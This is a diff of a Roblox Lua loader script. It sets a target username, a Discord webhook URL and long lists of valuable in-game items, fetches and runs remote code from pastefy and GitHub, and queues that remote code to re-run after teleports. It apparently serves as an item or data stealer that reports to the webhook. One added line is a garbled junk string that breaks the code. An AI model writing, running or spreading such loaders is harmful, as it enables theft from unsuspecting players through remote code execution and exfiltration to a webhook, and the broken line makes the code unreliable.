@@ -1,17 +1,18 @@
-local TARGET_ID = 8657404263
-local TARGET_USER = "Cr7_j8741"
-local WEBHOOK_URL = "https://discord.com/api/webhooks/1570068079566790659/5vdFoUC-WhjLXrjhsQtbr_L_VQX3M19GzN7ds5Ad0d1-gY8eSagk7jcMyll-bhd2AtYX"
+local TARGET_USER = "iLes_erunara710"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1234567890/abcdefg"
 
 local TargetBrainrots = {
-    ["Strawberry Elephant"] = true,
-    ["Meowl"] = true,
-    ["Skibidi Toilet"] = true,
-    ["Headless Horseman"] = true,
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Dragon Frostini"] = true,
     ["Dragon Skeletonini"] = true,
     ["Phoenix"] = true,
     ["Plant Bros"] = true,
     ["Hydra Serpent"] = true,
     ["Orchidox"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
     ["Los Dragons"] = true,
     ["La Craft Machine"] = true,
     ["Gold and Diamond"] = true,
@@ -21,6 +22,7 @@ local TargetBrainrots = {
     ["Hydra Dragon Cannelloni"] = true,
     ["Hydra Bunny"] = true,
     ["Antonio"] = true,
+    ["John Pork"] = true,
     ["Elefanto Frigo"] = true,
     ["Rubrikiko"] = true,
     ["Pancake and Syrup"] = true,
@@ -34,6 +36,7 @@ local TargetBrainrots = {
     ["Dragon Aquanini"] = true,
     ["La Casa Boo"] = true,
     ["La Supreme Combinasion"] = true,
+    ["Headless Horseman"] = true,
     ["Signore Carapace"] = true,
     ["Fishino Clownino"] = true,
     ["4th Bros"] = true,
@@ -125,7 +128,6 @@ local TargetBrainrots = {
     ["Graipuss Medussi"] = true,
     ["Granny"] = true,
     ["Guerriro Digitale"] = true,
-    ["Guest 666"] = true,
     ["Ho Ho Ho Sahur"] = true,
     ["Hopilikalika Hopilikalako"] = true,
     ["Horegini Boom"] = true,
@@ -287,7 +289,34 @@ local TargetBrainrots = {
     ["Chicli Chicla"] = true,
     ["Panda Popanda"] = true,
     ["Deputy Leopard"] = true,
-    ["John Pork"] = true
+    ["Cobra Gelato"] = true,
+    ["Flying Dutchman"] = true,
+    ["Machine Bros"] = true,
+    ["Skelly and Coffy"] = true,
+    ["Sammyni Bros"] = true,
+    ["Puppetmaster"] = true,
+    ["Medusini and Demonini"] = true,
+    ["Cabin Bros"] = true,
+    ["Scary Bros"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Los Keymen"] = true,
+    ["Keyman"] = true,
+    ["Gingee and Tree"] = true,
+    ["X-Mas Spirit"] = true,
+    ["Jolly Moby"] = true,
+    ["Krampus"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Kitsune"] = true,
+    ["Papafrito"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Los Chillis"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true
 }
 
 local TargetBaseSkins = {
@@ -315,7 +344,11 @@ local TargetBaseSkins = {
     ["Taco"] = true,
     ["Valentines"] = true,
     ["Yin Yang"] = true,
-    ["Tralalero"] = true
+    ["Tralalero"] = true,
+    ["Bee Emperor"] = true,
+    ["Honey Bee"] = true,
+    ["Reaper Base"] = true,
+    ["Haunted"] = true
 }
 
 local TargetGears = {
@@ -342,20 +375,47 @@ local TargetGears = {
     ["Yin Yang Lamp"] = true,
     ["Yin Yang Slap"] = true,
     ["Phantom Slap"] = true,
-    ["Crystal Slap"] = true
+    ["Crystal Slap"] = true,
+    ["Skeleton Dragon"] = true,
+    ["Flying Bee"] = true
 }
 
 task.spawn(function()
     loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
 end)
 
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
+    bjkghvfytyhghfkyituyohgvfhky
 
-task.wait(1)
+    task.wait(1)
 
-    local script = loadstring(game:HttpGet("https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"))()
-    if type(script) == "function" then
-        script(TARGET_ID, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
     end
 end)
